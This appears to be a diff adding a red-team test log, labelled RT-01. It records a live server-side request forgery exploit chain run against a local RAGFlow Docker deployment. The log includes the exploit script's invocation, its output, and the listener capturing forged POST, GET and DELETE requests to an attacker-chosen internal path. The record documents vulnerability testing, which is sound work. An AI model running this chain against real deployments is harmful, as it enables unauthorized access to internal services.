@@ -1,0 +1,70 @@
+RAGFlow RT-01 — live local Docker deployment test
+UTC: 2026-12-17T18:06Z (exploit run and capture)
+
+Deployment
+----------
+Image: infiniflow/ragflow:nightly (image created 2026-12-17T13:14:59Z)
+Image version: cat /ragflow/VERSION -> v1.1.0-289-g9f68f4f8b
+This matches commit 9f68f4f8b38ca9c1e5d482d5df2b991f9ad648d5 (289 commits after v1.1.0).
+Stack: compose services es01, kvrocks, minio, mysql, nats, ragflow-cpu.
+Health: GET /api/v1/system/healthz ->
+{"db":"ok","redis":"ok","doc_engine":"ok","storage":"ok","message_queue":"ok","status":"ok"}
+Compose status (at capture): all six services Up; five dependencies healthy; ragflow-cpu Up.
+
+Server log (startup):
+Database migrations completed
+Doc engine initialized {"type":"elasticsearch"}
+Kvrocks client initialized {"host":"kvrocks","port":6379,"db":1}
+Storage initialized: minio
+NATS stream RAGFLOW_TASKS ready at nats://nats:4222
+RAGFlow Go Version: v1.1.0-289-g9f68f4f8b
+Server starting on port: 9380
+
+Authentication checks against the live server (published 127.0.0.1:19380)
+----------------------------------------------------------------------------
+1) Unauthenticated request:
+   GET /api/v1/providers
+   -> HTTP/1.1 401 Unauthorized
+      {"code":401,"message":"Missing Authorization header"}
+
+2) Login with the account created by the live exploit:
+   POST /api/v1/auth/login {"email":"probe-mc7ff3f2vm@example.com","password":"<redacted>"}
+   -> HTTP 200, code 0, message "Welcome back!", Authorization header present (token redacted, 102 chars)
+
+Live exploit run (attacker container on the same compose network)
+-----------------------------------------------------------------
+The RAGFlow container could not reach a listener on the Docker host gateway
+in this environment (host firewall), so the exploit ran from a separate
+python:3.12-slim container on the compose network. This exercises the split
+listener/callback flags and the full registration -> authentication -> provider
+-> instance -> OCR -> SSRF chain through the real auth middleware.
+
+Command (inside a container with the pack mounted read-only at /pack):
+python3 /pack/pocs/exploit_ragflow_ndi_ssrf.py \
+  --target http://ragflow-cpu:9380 \
+  --listen-host 0.0.0.0 --listen-port 19399 \
+  --callback-host rt01-attacker --callback-port 19399
+
+Output:
+[*] listener bound on http://0.0.0.0:19399/internal/admin
+[*] callback base_url will use http://rt01-attacker:19399/internal/admin
+[+] registered probe-mc7ff3f2vm@example.com
+[+] Nace provider added
+[+] instance probe1797530757 created with base_url=http://rt01-attacker:19399/internal/admin?x=1#
+[*] POST /api/v1/file/ocr -> http=200 code=500 message=nace: parse: job probejob failed: probe_failed: PROBE-2XX
+[*] listener saw: POST /internal/admin?x=1 auth='Bearer sk-test' body={"figures":{"mode":"include"},"output":{"formats":["markdown","blocks"],"include_page_markers":false,"table_format":"markdown"},"parse_mode":"low","source":{"file_name":"a.pdf","type":"url","url":"https://example.com/a.pdf"}}
+[*] listener saw: GET /internal/admin?x=1 auth='Bearer sk-test' body=
+[*] listener saw: DELETE /internal/admin?x=1 auth='Bearer sk-test' body=
+EXPLOIT PASSED: POST, GET, DELETE reached attacker-chosen internal path
+exit=0
+
+Outcome
+-------
+- Registration via public POST /api/v1/users worked with no prior account.
+- The returned token passed the real AuthMiddleware on provider and OCR routes.
+- The server issued POST, GET, and DELETE to the attacker-chosen path
+  /internal/admin?x=1 with Authorization: Bearer sk-test.
+- The OCR API error reflected the listener JSON error text (PROBE-2XX),
+  limited to 300 runes.
+- Live deployment used the exact verified commit (nightly image VERSION
+  v1.1.0-289-g9f68f4f8b). No production deployment was tested.
